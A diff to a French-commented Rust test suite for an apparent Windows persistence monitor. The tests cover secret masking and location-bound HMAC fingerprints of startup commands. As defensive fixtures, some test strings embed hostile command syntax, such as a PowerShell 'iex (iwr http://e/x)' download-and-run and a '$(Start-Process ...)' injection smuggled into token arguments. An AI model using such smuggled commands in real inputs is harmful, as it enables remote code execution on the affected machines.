@@ -7569,8 +7569,8 @@ fn commande_tache_masquee_avant_de_couper() {
         let e = l.first().expect("entrée");
         // Revue de #328, D2 : empreinte à clé (HMAC-SHA256) de la commande entière, plus jamais son SHA-256 nu
         let sha256: String = Sha256::digest(commande.as_bytes()).iter().map(|b| format!("{b:02x}")).collect();
-        let empreinte = crate::persistance::empreinte_commande(&commande);
-        assert!(empreinte.len() == 64 && e.commande.ends_with(&format!("hmac-sha256 {empreinte}]")) && !e.commande.contains(&sha256),
+        let empreinte = crate::persistance::empreinte_commande(&crate::persistance::source_tache(r"\Tache", 0), &commande);
+        assert!(empreinte.len() == 67 && empreinte.starts_with("v2-") && e.commande.ends_with(&format!("hmac-sha256 {empreinte}]")) && !e.commande.contains(&sha256),
             "empreinte de la commande entière, cas {i}");
         assert!(e.empreinte == empreinte, "empreinte de l'entrée, cas {i}");
         let mut a = crate::persistance::alerter(e, "NOUVEAU");
@@ -7578,7 +7578,7 @@ fn commande_tache_masquee_avant_de_couper() {
         assert!(!fuite_du_secret(&a.raisons) && !fuite_du_secret(&e.commande), "cas {i}");
     }
     // Commande sous la borne : masquée entière (revue de #324, A324-6), la copie pour l'analyse garde la commande
-    assert!(crate::persistance::commande_bornee("outil -Password Zq7") == ("outil -Password ***".to_string(), Some("outil -Password Zq7".to_string())), "commande courte masquée");
+    assert!(crate::persistance::commande_bornee("outil -Password Zq7", "") == ("outil -Password ***".to_string(), Some("outil -Password Zq7".to_string())), "commande courte masquée");
 }
 
 /// Audit de #324, S324-03 : une tâche de plus de 4 096 caractères publie sa commande secrets masqués ; la détection
@@ -13475,8 +13475,8 @@ fn masquer_jetons_cout_lineaire() {
 fn demarrage_commandes_masquees() {
     let j = JETON_ESSAI;
     let mut l = Vec::new();
-    crate::persistance::ajouter(&mut l, "Run (HKLM)", "Outil", &format!(r#""C:\O\outil.exe" --password {j} -x"#));
-    crate::persistance::ajouter(&mut l, "WMI", "Consommateur", &format!("cmd /c net use \\\\srv\\c {j} /user:a"));
+    crate::persistance::ajouter(&mut l, "essai:outil", "Run (HKLM)", "Outil", &format!(r#""C:\O\outil.exe" --password {j} -x"#));
+    crate::persistance::ajouter(&mut l, "essai:wmi", "WMI", "Consommateur", &format!("cmd /c net use \\\\srv\\c {j} /user:a"));
     crate::persistance::entrees_de_tache(&mut l, r"\Tache", true, &[crate::persistance::ActionTache::Exec(r"C:\O\outil.exe".into(),
         format!("--token {j}"))]);
     assert!(l.len() == 3, "{} entrées", l.len());
@@ -13489,7 +13489,7 @@ fn demarrage_commandes_masquees() {
     }
     assert!(crate::persistance::cible(l[0].commande_pour_analyse()) == r"C:\O\outil.exe", "cible");
     // Commande sans secret : aucune copie pour l'analyse
-    crate::persistance::ajouter(&mut l, "Run (HKLM)", "Autre", r"C:\O\autre.exe -x");
+    crate::persistance::ajouter(&mut l, "essai:autre", "Run (HKLM)", "Autre", r"C:\O\autre.exe -x");
     assert!(l[3].commande == r"C:\O\autre.exe -x" && l[3].commande_analysee.is_none());
     // Comparaison à la référence. Lue sur le disque (masquée, sans copie d'analyse) : même commande, aucune alerte
     // MODIFIÉE ; ancienne référence non masquée et sans empreinte (écrite avant cette version) : pas d'alerte non plus
@@ -13511,14 +13511,14 @@ fn demarrage_commandes_masquees() {
     }
     // Référence en mémoire (copie d'analyse gardée) : un changement du seul secret se voit, sans le montrer
     let mut change = Vec::new();
-    crate::persistance::ajouter(&mut change, "Run (HKLM)", "Outil", &format!(r#""C:\O\outil.exe" --password {j}2 -x"#));
+    crate::persistance::ajouter(&mut change, "essai:outil", "Run (HKLM)", "Outil", &format!(r#""C:\O\outil.exe" --password {j}2 -x"#));
     let reference = std::collections::HashMap::from([(l[0].cle.clone(), l[0].clone())]);
     let (alertes, modifie) = crate::persistance::comparer(&reference, &mut change, false, &mut Default::default());
     assert!(modifie && alertes.len() == 1 && alertes[0].raisons.contains("MODIFIÉ"), "{} alertes", alertes.len());
     assert!(!fuite_du_jeton(&alertes[0].raisons), "alerte MODIFIÉE");
     // Commande d'une tâche bornée : secrets masqués aussi sous la borne
-    assert!(crate::persistance::commande_bornee("outil -Password Zq7") == ("outil -Password ***".to_string(), Some("outil -Password Zq7".to_string())));
-    assert!(crate::persistance::commande_bornee("outil -x") == ("outil -x".to_string(), None));
+    assert!(crate::persistance::commande_bornee("outil -Password Zq7", "") == ("outil -Password ***".to_string(), Some("outil -Password Zq7".to_string())), "courte");
+    assert!(crate::persistance::commande_bornee("outil -x", "") == ("outil -x".to_string(), None), "sans secret");
 }
 
 /// Revue de #324, A324-5 et A324-2 : dpi.json (lisible par les comptes lecteurs) gardait la chaîne de requête des
@@ -13622,7 +13622,7 @@ fn demarrage_cible_masquee() {
                           format!(r"net use Z: \\srv\s {j} /user:moi & C:\x\app.exe"), format!("https://{j}@exemple.test/x.exe")]
         .iter().enumerate() {
         let mut l = Vec::new();
-        crate::persistance::ajouter(&mut l, "Run (HKLM)", "Outil", commande);
+        crate::persistance::ajouter(&mut l, "essai:outil", "Run (HKLM)", "Outil", commande);
         let mut e = l.into_iter().next().expect("entrée");
         crate::persistance::evaluer_entree(&mut e, &mut |_| String::new());
         assert!(!fuite_du_jeton(&e.cible), "cible, cas {i}");
@@ -13646,7 +13646,7 @@ fn demarrage_cible_masquee() {
 fn demarrage_empreinte_a_cle() {
     let releve = |commande: &str| {
         let mut l = Vec::new();
-        crate::persistance::ajouter(&mut l, "Run (HKCU)", "Outil", commande);
+        crate::persistance::ajouter(&mut l, "essai:outil", "Run (HKCU)", "Outil", commande);
         l.into_iter().next().expect("entrée")
     };
     let disque = |e: &crate::commun::EntreeDemarrage| -> crate::commun::EntreeDemarrage {
@@ -13655,7 +13655,7 @@ fn demarrage_empreinte_a_cle() {
     let avant = releve(r#"outil.exe -Token "$(iex (iwr http://e/x))""#);
     let apres = releve(r#"outil.exe -Token "$(iex (iwr http://e/y))""#);
     assert!(avant.commande == apres.commande, "textes publiés identiques");
-    assert!(avant.empreinte.len() == 64 && avant.empreinte != apres.empreinte, "empreintes");
+    assert!(avant.empreinte.len() == 67 && avant.empreinte.starts_with("v2-") && avant.empreinte != apres.empreinte, "empreintes");
     let json = serde_json::to_string(&avant).expect("JSON");
     assert!(json.contains("\"Empreinte\"") && !json.contains("iex"), "JSON de {} octets", json.len());
     let reference = std::collections::HashMap::from([(avant.cle.clone(), disque(&avant))]);
@@ -13695,7 +13695,7 @@ fn demarrage_tache_tronquee_par_empreinte() {
     let reference = std::collections::HashMap::from([(e.cle.clone(), ancienne.clone())]);
     let (alertes, modifie) = crate::persistance::comparer(&reference, &mut [e.clone()], false, &mut Default::default());
     assert!(alertes.is_empty() && modifie, "ancienne référence tronquée : {} alertes", alertes.len());
-    ancienne.empreinte = "f".repeat(64);
+    ancienne.empreinte = format!("v2-{}", "f".repeat(64));
     let reference = std::collections::HashMap::from([(e.cle.clone(), ancienne)]);
     let (alertes, _) = crate::persistance::comparer(&reference, &mut [e.clone()], false, &mut Default::default());
     assert!(alertes.len() == 1, "empreinte différente : {} alertes", alertes.len());
@@ -13719,4 +13719,92 @@ fn demarrage_reference_masquee_a_la_lecture() {
     let neuve = crate::persistance::reference_relue(vec![ancienne], true);
     assert!(neuve.values().all(|e| e.empreinte.is_empty()), "clé neuve : empreintes oubliées");
     assert!(include_str!("persistance.rs").contains("let reference = reference_relue(sauvegarde.unwrap_or_default(), cle_empreintes().neuve);"));
+}
+
+/// Revue de #328, S328-07 : l'empreinte publiée ne sert plus d'oracle en ligne. Elle porte sur l'emplacement exact de
+/// l'entrée (ruche et SID, chemin de clé et nom de valeur, chemin de tâche et action, fichier, consommateur WMI) suivi de
+/// la commande : la même commande posée ailleurs (valeur Run d'un compte standard) donne une autre empreinte. Même
+/// emplacement et même commande : même empreinte, d'un démarrage à l'autre (clé relue). Ancienne empreinte, sans
+/// emplacement : réenregistrée sans alerte
+#[test]
+fn demarrage_empreinte_par_emplacement() {
+    use crate::persistance::{empreinte_commande, source_tache};
+    let commande = r"C:\o\outil.exe --password Ete2026";
+    let tache = source_tache(r"\Sauvegarde", 0);
+    let run = r"registre:HKU\S-1-5-21-1-2-3-1001\SOFTWARE\Microsoft\Windows\CurrentVersion\Run|Sauvegarde";
+    assert!(empreinte_commande(&tache, commande) != empreinte_commande(run, commande), "deux emplacements, deux empreintes");
+    assert!(empreinte_commande(&tache, commande) == empreinte_commande(&tache, commande), "même emplacement, même empreinte");
+    assert!(empreinte_commande(&tache, commande) != empreinte_commande(&source_tache(r"\Sauvegarde", 1), commande), "action suivante");
+    // Séparateur 0x00 : l'emplacement ne peut pas déborder sur la commande
+    assert!(empreinte_commande("a", "bc") != empreinte_commande("ab", "c"), "séparation de l'emplacement et de la commande");
+    // La marque d'une tâche tronquée porte la même empreinte que l'entrée
+    let mut l = Vec::new();
+    let args = format!("--password Ete2026 {}", "x".repeat(5000));
+    crate::persistance::entrees_de_tache(&mut l, r"\Sauvegarde", true, &[crate::persistance::ActionTache::Exec(r"C:\o\outil.exe".into(), args.clone())]);
+    let e = l.into_iter().next().expect("entrée");
+    assert!(e.empreinte == empreinte_commande(&tache, &format!(r"C:\o\outil.exe {args}")) && e.commande.ends_with(&format!("hmac-sha256 {}]", e.empreinte)),
+        "marque de la tâche tronquée");
+    // Empreinte d'avant (64 caractères hexadécimaux, sans emplacement) : réenregistrée sans alerte
+    let mut ancienne = e.clone();
+    ancienne.empreinte = "c".repeat(64);
+    ancienne.commande_analysee = None;
+    let reference = std::collections::HashMap::from([(e.cle.clone(), ancienne)]);
+    let (alertes, modifie) = crate::persistance::comparer(&reference, &mut [e.clone()], false, &mut Default::default());
+    assert!(alertes.is_empty() && modifie, "ancienne empreinte : {} alertes", alertes.len());
+    // Contrôle du source : chaque relevé passe son emplacement (ruche du registre, chemin de tâche, fichier, WMI)
+    let src = include_str!("persistance.rs").replace("\r\n", "\n");
+    for motif in ["valeurs(l, &hklm, \"HKLM\", RUN, KEY_WOW64_64KEY,", "valeurs(l, &hku, \"HKU\", &format!(r\"{sid}\\{RUN}\"),",
+                  "&format!(\"fichier:{chemin}\")", "&format!(r\"wmi:root\\subscription:{classe}.Name={nom}\")",
+                  "let source = source_tache(chemin, i);"] {
+        assert!(src.contains(motif), "emplacement : {motif}");
+    }
+}
+
+/// Revue de #328, S328-08 : la remarque des zones masquées voit aussi la syntaxe d'exécution de PowerShell et de cmd
+/// (`$(`, `;`, accent grave, parenthèses, `%`, `!`, retour à la ligne), pas seulement `& | < > ^`
+#[test]
+fn demarrage_zone_masquee_syntaxe_powershell() {
+    let evaluee = |commande: &str| {
+        let mut l = Vec::new();
+        crate::persistance::ajouter(&mut l, "essai:outil", "Run (HKCU)", "Outil", commande);
+        let mut e = l.into_iter().next().expect("entrée");
+        crate::persistance::evaluer_entree(&mut e, &mut |_| "Éditeur".into());
+        e.remarque.contains(crate::persistance::REMARQUE_ZONE_MASQUEE)
+    };
+    for (i, commande) in [r#"powershell -c Connect-X -Token "$(Start-Process C:\Users\Public\e.exe)""#,
+                          r#"outil.exe --password "a;b""#, "outil.exe --password \"a`b\"", r#"outil.exe --password "%TEMP%x""#,
+                          r#"outil.exe --password "a!b!""#, r#"outil.exe --password "a&b""#].iter().enumerate() {
+        assert!(evaluee(commande), "syntaxe d'exécution masquée, cas {i}");
+    }
+    for (i, commande) in ["outil.exe --password Abc-123_x.y:z/+=~@#", "outil.exe --token abc123 & echo (fin)"].iter().enumerate() {
+        assert!(!evaluee(commande), "jeton simple, cas {i}");
+    }
+}
+
+/// Revue de #328, E1 : une clé des empreintes neuve (créée, remplacée) ou gardée en mémoire seulement se voit dans la
+/// santé de la collecte Persistance (détail publié ; état partiel tant que la clé n'est pas sur le disque), pas seulement
+/// dans le journal
+#[test]
+fn demarrage_cle_dans_la_sante() {
+    use crate::persistance::{sante_cle, EtatCle};
+    assert!(sante_cle(EtatCle::Relue) == (false, ""), "clé relue : rien");
+    let (degradee, detail) = sante_cle(EtatCle::Creee);
+    assert!(!degradee && detail.contains("clé des empreintes neuve"), "créée");
+    let (degradee, detail) = sante_cle(EtatCle::Remplacee);
+    assert!(!degradee && detail.contains("clé des empreintes neuve"), "remplacée");
+    let (degradee, detail) = sante_cle(EtatCle::EnMemoire);
+    assert!(degradee && detail.contains("mémoire"), "en mémoire");
+    let (degradee, detail) = sante_cle(EtatCle::Absente);
+    assert!(degradee && !detail.is_empty(), "absente");
+    let n = include_str!("moniteur.rs").replace("\r\n", "\n");
+    assert!(n.contains("let (cle_degradee, detail_cle) = persistance::sante_cle(persistance::cle_empreintes().etat);"));
+    assert!(n.contains("} else if cle_degradee {\n                        collectes::partielle(Collecte::Persistance, detail_cle);"));
+    assert!(n.contains("collectes::detail(Collecte::Persistance, detail_cle);"));
+}
+
+/// Revue de #328, E3 : un premier mot qui commence par « % » (variable non résolue) est lu comme un chemin à blancs,
+/// jusqu'à la première extension connue
+#[test]
+fn cible_variable_non_resolue_chemin_a_blancs() {
+    assert!(crate::persistance::cible(r"%UNSET_VAR%\App Dir\x.exe -a") == r"%UNSET_VAR%\App Dir\x.exe", "variable non résolue");
 }
